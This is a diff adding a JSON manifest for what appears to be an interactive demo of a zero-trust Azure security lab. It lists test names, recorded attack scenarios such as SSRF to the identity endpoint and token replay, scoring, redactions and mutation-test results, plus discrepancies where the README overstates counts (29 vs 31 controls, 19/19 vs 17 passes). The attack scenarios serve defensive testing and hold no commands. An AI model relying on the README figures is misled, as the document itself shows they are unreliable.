+    "file_sha256": "0ce97907ccc724ee2df2b1ae0c01800c43c77d18922c9bfbca59d7d51e75ca2b"
+   },
+   {
+    "file": "tests/test_design.py",
+    "name": "test_no_public_ip_anywhere",
+    "cases": 1,
+    "file_sha256": "0ce97907ccc724ee2df2b1ae0c01800c43c77d18922c9bfbca59d7d51e75ca2b"
+   },
+   {
+    "file": "tests/test_design.py",
+    "name": "test_vm_hardening",
+    "cases": 1,
+    "file_sha256": "0ce97907ccc724ee2df2b1ae0c01800c43c77d18922c9bfbca59d7d51e75ca2b"
+   },
+   {
+    "file": "tests/test_design.py",
+    "name": "test_nsg_denies_all_inbound",
+    "cases": 1,
+    "file_sha256": "0ce97907ccc724ee2df2b1ae0c01800c43c77d18922c9bfbca59d7d51e75ca2b"
+   },
+   {
+    "file": "tests/test_design.py",
+    "name": "test_subnet_uses_key_vault_service_endpoint",
+    "cases": 1,
+    "file_sha256": "0ce97907ccc724ee2df2b1ae0c01800c43c77d18922c9bfbca59d7d51e75ca2b"
+   },
+   {
+    "file": "tests/test_traceability.py",
+    "name": "test_every_row_is_complete",
+    "cases": 1,
+    "file_sha256": "0a057c46c43dae4f460e626bfbc15258775889935ff065cdfd026bcd3a8452e5"
+   },
+   {
+    "file": "tests/test_traceability.py",
+    "name": "test_control_ids_are_unique",
+    "cases": 1,
+    "file_sha256": "0a057c46c43dae4f460e626bfbc15258775889935ff065cdfd026bcd3a8452e5"
+   },
+   {
+    "file": "tests/test_traceability.py",
+    "name": "test_threat_model_defines_threats",
+    "cases": 1,
+    "file_sha256": "0a057c46c43dae4f460e626bfbc15258775889935ff065cdfd026bcd3a8452e5"
+   },
+   {
+    "file": "tests/test_traceability.py",
+    "name": "test_every_control_points_at_real_threats",
+    "cases": 1,
+    "file_sha256": "0a057c46c43dae4f460e626bfbc15258775889935ff065cdfd026bcd3a8452e5"
+   },
+   {
+    "file": "tests/test_traceability.py",
+    "name": "test_every_threat_has_at_least_one_control",
+    "cases": 1,
+    "file_sha256": "0a057c46c43dae4f460e626bfbc15258775889935ff065cdfd026bcd3a8452e5"
+   },
+   {
+    "file": "tests/test_traceability.py",
+    "name": "test_every_control_has_indexed_evidence",
+    "cases": 1,
+    "file_sha256": "0a057c46c43dae4f460e626bfbc15258775889935ff065cdfd026bcd3a8452e5"
+   },
+   {
+    "file": "tests/test_traceability.py",
+    "name": "test_core_zero_trust_controls_present",
+    "cases": 1,
+    "file_sha256": "0a057c46c43dae4f460e626bfbc15258775889935ff065cdfd026bcd3a8452e5"
+   },
+   {
+    "file": "tests/test_repo_hygiene.py",
+    "name": "test_no_credentials_in_repository",
+    "cases": 1,
+    "file_sha256": "ba38d685b2fe2627118bd26f78f67ae2a67a616c731c5c7791f878cf65f466fc"
+   },
+   {
+    "file": "tests/test_repo_hygiene.py",
+    "name": "test_local_state_is_gitignored",
+    "cases": 1,
+    "file_sha256": "ba38d685b2fe2627118bd26f78f67ae2a67a616c731c5c7791f878cf65f466fc"
+   },
+   {
+    "file": "tests/test_repo_hygiene.py",
+    "name": "test_ci_has_no_azure_credentials_and_read_only_token",
+    "cases": 1,
+    "file_sha256": "ba38d685b2fe2627118bd26f78f67ae2a67a616c731c5c7791f878cf65f466fc"
+   },
+   {
+    "file": "tests/test_repo_hygiene.py",
+    "name": "test_deploy_uses_oidc_manual_trigger_and_environment",
+    "cases": 1,
+    "file_sha256": "ba38d685b2fe2627118bd26f78f67ae2a67a616c731c5c7791f878cf65f466fc"
+   },
+   {
+    "file": "tests/test_repo_hygiene.py",
+    "name": "test_probe_never_prints_secret_values",
+    "cases": 1,
+    "file_sha256": "ba38d685b2fe2627118bd26f78f67ae2a67a616c731c5c7791f878cf65f466fc"
+   },
+   {
+    "file": "tests/test_repo_hygiene.py",
+    "name": "test_linux_files_use_lf_line_endings",
+    "cases": 1,
+    "file_sha256": "ba38d685b2fe2627118bd26f78f67ae2a67a616c731c5c7791f878cf65f466fc"
+   },
+   {
+    "file": "tests/test_app_ssrf_guard.py",
+    "name": "test_internal_or_non_http_targets_are_rejected",
+    "cases": 10,
+    "file_sha256": "3125f74dd881c476c3d1e518efc482fca366a4d98c7b3f946522e77137873d3b"
+   },
+   {
+    "file": "tests/test_app_ssrf_guard.py",
+    "name": "test_public_ip_literal_is_allowed",
+    "cases": 1,
+    "file_sha256": "3125f74dd881c476c3d1e518efc482fca366a4d98c7b3f946522e77137873d3b"
+   }
+  ],
+  "tests_total": 43
+ },
+ "discrepancies": [
+  {
+   "claim": "README: NIST SP 800-53 Rev 5 (29 controls)",
+   "quote": "| **Frameworks** | NIST SP 800-53 Rev 5 (29 controls) · NIST CSF 2.0 · NIST SP 800-207 · OWASP Top 10 / CI/CD Top 10 / ASVS · CIS Azure · MITRE ATT&CK · MCSB |",
+   "files_say": 31,
+   "what": "rows in controls/control-mapping.csv (unique control IDs)"
+  },
+  {
+   "claim": "README: Azure execution, 19/19 control-plane checks",
+   "quote": "- [x] Azure execution — baseline deployed, 19/19 control-plane checks (2026-10-28)",
+   "files_say": 17,
+   "what": "PASS lines in EVD-007-verify-run.txt"
+  },
+  {
+   "claim": "README and evidence/README.md: 26 files",
+   "quote": "- [x] Real evidence captured — `evidence/2026-10-28/` (26 files, SHA-256 verified)",
+   "files_say": 32,
+   "what": "files hashed in evidence/2026-10-28/SHA256SUMS.txt"
+  },
+  {
+   "claim": "evidence/README.md lists EVD-007 as EVD-007b-workload-probes.txt and EVD-013 as EVD-013-attack-run.txt",
+   "quote": "| EVD-007 | `EVD-007b-workload-probes.txt` | ... ; | EVD-013 | `EVD-013-attack-run.txt` | ...",
+   "files_say": "EVD-007-verify-run.txt; nine EVD-013-attacks-<timestamp>.txt transcripts",
+   "what": "the files actually in evidence/2026-10-28/"
+  },
+  {
+   "claim": "evidence/README.md lists EVD-011 as EVD-011-security-defaults.png",
+   "quote": "| EVD-011 | `EVD-011-security-defaults.png` | ...",
+   "files_say": "no EVD-011 file in evidence/2026-10-28/",
+   "what": "EVD-011 is a behavioural PASS in the index only; it is not replayed"
+  }
+ ],
+ "moves": [
+  {
+   "id": "fetch",
+   "kind": "live",
+   "label": "Send the app a GET (/health, /secret-check, /fetch?url=...) in any of its three modes",
+   "how": "ztapp.handle(mode, path): the port decides the route, the SSRF guard's verdict, the log line and the response",
+   "stops_at": "read_secret and the outbound fetch: those are replayed if recorded, otherwise shown as 'not recorded'"
+  },
+  {
+   "id": "guard",
+   "kind": "live",
+   "label": "Try to get a URL past the F-005 fix (mode 2)",
+   "how": "ztapp.ssrfRejectReason(url) with the stub resolver; a block scores for the defender, live",
+   "limits": "names resolve from a two-entry table, not DNS; DNS rebinding (the documented residual risk in T17) cannot be shown live"
+  },
+  {
+   "id": "trace",
+   "kind": "live",
+   "label": "Delete or edit a row of controls/control-mapping.csv and see which traceability tests break",
+   "how": "proof.traceability(csvText): the seven tests of tests/test_traceability.py, ported"
+  },
+  {
+   "id": "A01",
+   "kind": "replay",
+   "label": "Insider asks Arc for the machine's token",
+   "steps": 1
+  },
+  {
+   "id": "A02",
+   "kind": "replay",
+   "label": "Hunt for credentials on disk and in the app's memory",
+   "steps": 1
+  },
+  {
+   "id": "A03",
+   "kind": "replay",
+   "label": "SSRF to the identity endpoint (OWASP A10), app restarted with ZT_VULN_SSRF=1",
+   "steps": 4
+  },
+  {
+   "id": "A08",
+   "kind": "replay",
+   "label": "Re-test F-005 after the fix (ZT_VULN_SSRF=2: scheme allow-list, internal-IP block, no redirects)",
+   "steps": 2
+  },
+  {
+   "id": "A04",
+   "kind": "replay",
+   "label": "Assume breach: root on the server, what is the blast radius?",
+   "steps": 12
+  },
+  {
+   "id": "A05",
+   "kind": "replay",
+   "label": "Steal the token and replay it from another machine",
+   "steps": 2
+  },
+  {
+   "id": "A06",
+   "kind": "replay",
+   "label": "SSH brute force and unknown keys",
+   "steps": 3
+  },
+  {
+   "id": "A07",
+   "kind": "replay",
+   "label": "Local privilege escalation attempts by the insider",
+   "steps": 2
+  }
+ ],
+ "scoring": {
+  "verdicts": {
+   "held": "the control held: defender +1",
+   "finding": "the attacker got through, as recorded: attacker +1 (the finding ID is shown)",
+   "by design": "allowed on purpose (root is the workload): no score",
+   "informational": "no score",
+   "fail": "a recorded failure that was later fixed: shown in history, never scored"
+  },
+  "label_live": "Computed now in your browser by a port of app/zt_app.py (checked against the Python original).",
+  "label_replay": "Recorded on {date}, evidence {evidence} ({file}). This is a replay, not a live call to Azure.",
+  "recorded_totals": {
+   "held": 22,
+   "finding": 2,
+   "by design": 2,
+   "informational": 1
+  }
+ },
+ "redactions": [
+  {
+   "kind": "GitHub immutable owner/repo id in the OIDC subject",
+   "count": 2,
+   "where": [
+    "EVD-010-federated-credential.json"
+   ],
+   "marker": "<redacted:github-id>"
+  },
+  {
+   "kind": "Key Vault name (unique per deployment)",
+   "count": 1,
+   "where": [
+    "EVD-007-verify-run.txt"
+   ],
+   "marker": "<redacted:vault-name>"
+  },
+  {
+   "kind": "SHA-256 prefix of the live secret value",
+   "count": 1,
+   "where": [
+    "EVD-013-attacks-20261028T143445.txt"
+   ],
+   "marker": "<redacted:secret-hash-prefix>"
+  },
+  {
+   "kind": "lab or public IP address",
+   "count": 8,
+   "where": [
+    "EVD-013-attacks-20261028T143445.txt",
+    "EVD-013-attacks-20261028T144241.txt",
+    "attacks/run-attacks.sh"
+   ],
+   "marker": "<redacted:ip>"
+  }
+ ],
+ "offline_check": {
+  "claims": 40,
+  "excerpts_found_verbatim": true,
+  "file_hashes_match_SHA256SUMS": true,
+  "oracle": {
+   "seeds": [
+    1,
+    2
+   ],
+   "cases": 12102,
+   "identical": 12102,
+   "python": "3.14.10"
+  },
+  "mutations": [
+   {
+    "mutation": "F-005 again: the scheme allow-list also lets file:// through",
+    "cases": 12102,
+    "identical": 12020,
+    "caught": 82
+   },
+   {
+    "mutation": "private ranges forgotten: is_private dropped from the internal check",
+    "cases": 12102,
+    "identical": 11760,
+    "caught": 342
+   },
+   {
+    "mutation": "routing on urlsplit instead of urlparse: ';params' stop being split off the path",
+    "cases": 12102,
+    "identical": 11702,
+    "caught": 400
+   }
+  ],
+  "traceability": {
+   "against": "tests/test_traceability.py",
+   "seeds": [
+    1,
+    2
+   ],
+   "cases": 2000,
+   "identical": 2000,
+   "all_pass_cases": 428
+  }
+ }
+}
